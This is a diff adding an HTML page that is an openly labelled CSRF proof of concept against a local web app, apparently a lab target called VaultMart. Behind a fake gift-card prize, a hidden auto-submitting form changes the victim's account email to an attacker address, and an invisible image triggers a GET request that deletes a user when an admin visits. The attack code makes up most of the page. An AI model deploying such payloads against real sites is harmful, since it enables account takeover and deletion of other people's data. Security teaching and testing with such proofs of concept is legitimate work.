@@ -1,0 +1,46 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <title>Totally Free Gift Cards</title>
+  <style>
+    body { font-family: system-ui, sans-serif; background: #0b1020; color: #e2e8f0; display: grid; place-items: center; min-height: 100vh; margin: 0; }
+    .card { background: #151b34; border: 1px solid #334155; border-radius: 18px; padding: 2.5rem; max-width: 560px; }
+    h1 { margin: 0 0 .5rem; font-size: 1.6rem; }
+    p { color: #94a3b8; line-height: 1.6; }
+    code { background: #0b1020; border: 1px solid #334155; border-radius: 6px; padding: .1rem .4rem; color: #fda4af; }
+    .status { margin-top: 1.5rem; padding: .8rem 1rem; border-radius: 10px; background: rgba(99,102,241,.15); border: 1px solid #4338ca; font-size: .85rem; }
+  </style>
+</head>
+<body>
+  <div class="card">
+    <h1>🎁 You won a $100 VaultMart gift card!</h1>
+    <p>Nobody clicked anything. This page is a CSRF proof of concept.</p>
+    <p>The form below is submitted automatically to
+      <code>http://127.0.0.1:5000/account</code> with your VaultMart session cookie,
+      silently changing your profile email to <code>attacker@evil.test</code>.</p>
+    <p>If an <strong>admin</strong> opens this page, the invisible image at the
+      bottom also fires <code>/admin/user/3/delete</code> (GET-based CSRF).</p>
+
+    <form id="csrf" method="POST" action="http://127.0.0.1:5000/account" style="display:none">
+      <input name="email" value="attacker@evil.test">
+      <input name="bio" value="pwned by CSRF">
+    </form>
+
+    <!-- GET-based CSRF: deletes user #3 (bob) as soon as an admin loads this page -->
+    <img src="http://127.0.0.1:5000/admin/user/3/delete" width="1" height="1" alt=""
+         onerror="this.style.display='none'">
+
+    <div class="status">
+      Serving this file from <code>http://127.0.0.1:8000</code> keeps it same-site with
+      the app (different port, same site), so the Lax session cookie is still sent —
+      exactly the real-world CSRF condition.
+    </div>
+  </div>
+
+  <script>
+    // Submit immediately -- the victim sees only a harmless "prize" page.
+    document.getElementById('csrf').submit();
+  </script>
+</body>
+</html>
